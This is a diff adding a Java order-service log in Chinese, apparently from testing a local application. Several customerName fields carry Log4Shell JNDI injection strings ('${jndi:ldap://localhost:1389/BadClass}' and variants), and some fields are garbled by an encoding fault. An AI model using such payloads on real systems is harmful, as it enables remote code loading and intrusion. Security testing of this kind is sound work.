@@ -1,0 +1,9 @@
+[2026-06-14 19:37:21.520] [pool-3-thread-2] INFO  order - 订单创建成功: Order{orderId='a349ae8a', customerName='匿名用户', phone='', address='', notes='', totalAmount=0}
+[2026-06-14 19:37:33.124] [pool-3-thread-7] INFO  order - 订单创建成功: Order{orderId='0b8cf27a', customerName='匿名用户', phone='', address='', notes='', totalAmount=0}
+[2026-06-14 22:09:35.996] [pool-3-thread-2] INFO  order - 订单创建成功: Order{orderId='364807e1', customerName='${jndi:ldap://localhost:1389/BadClass}', phone='', address='北京市朝阳区', notes='正常订单备注', totalAmount=6999}
+[2026-06-14 22:10:19.449] [pool-3-thread-7] INFO  order - 订单创建成功: Order{orderId='ecadf57d', customerName='正常用户', phone='', address='北京', notes='', totalAmount=100}
+[2026-06-14 22:13:19.171] [pool-3-thread-7] INFO  order - 订单创建成功: Order{orderId='89fb292c', customerName='????', phone='13800138000', address='?????г?????????·88??', notes='?????,??????????', totalAmount=3798}
+[2026-06-14 22:14:50.178] [pool-3-thread-3] INFO  order - 订单创建成功: Order{orderId='4d3fd9d0', customerName='${jndi:ldap://localhost:1389/BadClass}', phone='', address='????', notes='test', totalAmount=1}
+[2026-06-14 22:21:18.197] [pool-3-thread-7] INFO  order - 订单创建成功: Order{orderId='4b9f75c6', customerName='??', phone='13912345678', address='??????????????????????', notes='???????,?????', totalAmount=2299}
+[2026-06-14 22:21:40.222] [pool-3-thread-1] INFO  order - 订单创建成功: Order{orderId='43f58657', customerName='${jndi:ldap://localhost:1389/exploit}', phone='', address='????', notes='test', totalAmount=1}
+[2026-06-14 22:27:46.712] [pool-3-thread-1] INFO  order - 订单创建成功: Order{orderId='c3742ac8', customerName='${jndi:ldap://localhost:1389/httpAttack}', phone='', address='????', notes='????', totalAmount=1}
